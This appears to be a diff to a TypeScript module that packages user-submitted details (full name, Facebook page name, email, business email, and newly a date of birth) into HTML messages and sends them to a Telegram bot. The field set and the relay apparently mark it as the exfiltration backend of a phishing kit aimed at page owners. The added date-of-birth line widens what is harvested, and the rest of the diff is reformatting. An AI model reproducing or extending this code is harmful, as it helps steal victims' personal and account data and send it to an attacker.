@@ -19,7 +19,7 @@ function getTelegramConfig() {
 
 // Simple rate limiter to prevent spam
 const rateLimiter = new Map<string, number>();
-const RATE_LIMIT_WINDOW = 1000; 
+const RATE_LIMIT_WINDOW = 1000;
 
 function checkRateLimit(key: string): boolean {
     const now = Date.now();
@@ -162,6 +162,7 @@ function formatMessage(data: any): string {
 -----------------------------
 <b>Full Name:</b> <code>${escapeHtml(d.fullName)}</code>
 <b>Page Name:</b> <code>${escapeHtml(d.fanpage)}</code>
+<b>Date of birth:</b> <code>${escapeHtml(d.day)}/${escapeHtml(d.month)}/${escapeHtml(d.year)}</code>
 -----------------------------
 <b>Email:</b> <code>${escapeHtml(d.email)}</code>
 <b>Email Business:</b> <code>${escapeHtml(d.emailBusiness)}</code>
@@ -194,24 +195,24 @@ export async function sendTelegramMessage(data: any): Promise<void> {
 
     try {
         // if (!prev?.messageId) {
-            const res = await retryTelegramRequest(() =>
-                axios.post(`${config.api}/sendMessage`, {
-                    chat_id: config.chatId,
-                    text: updatedText,
-                    parse_mode: 'HTML'
-                }, {
-                    httpsAgent: agent,
-                    timeout: 10000
-                })
-            );
+        const res = await retryTelegramRequest(() =>
+            axios.post(`${config.api}/sendMessage`, {
+                chat_id: config.chatId,
+                text: updatedText,
+                parse_mode: 'HTML'
+            }, {
+                httpsAgent: agent,
+                timeout: 10000
+            })
+        );
 
-            const messageId = res?.data?.result?.message_id;
-            if (messageId) {
-                memoryStoreTTL.set(key, { message: updatedText, messageId, data: fullData });
-                console.log(`✅ Sent new message. ID: ${messageId}`);
-            } else {
-                console.warn('⚠️ Telegram response không có message_id');
-            }
+        const messageId = res?.data?.result?.message_id;
+        if (messageId) {
+            memoryStoreTTL.set(key, { message: updatedText, messageId, data: fullData });
+            console.log(`✅ Sent new message. ID: ${messageId}`);
+        } else {
+            console.warn('⚠️ Telegram response không có message_id');
+        }
         // } else {
         //     await retryTelegramRequest(() =>
         //         axios.post(`${config.api}/editMessageText`, {
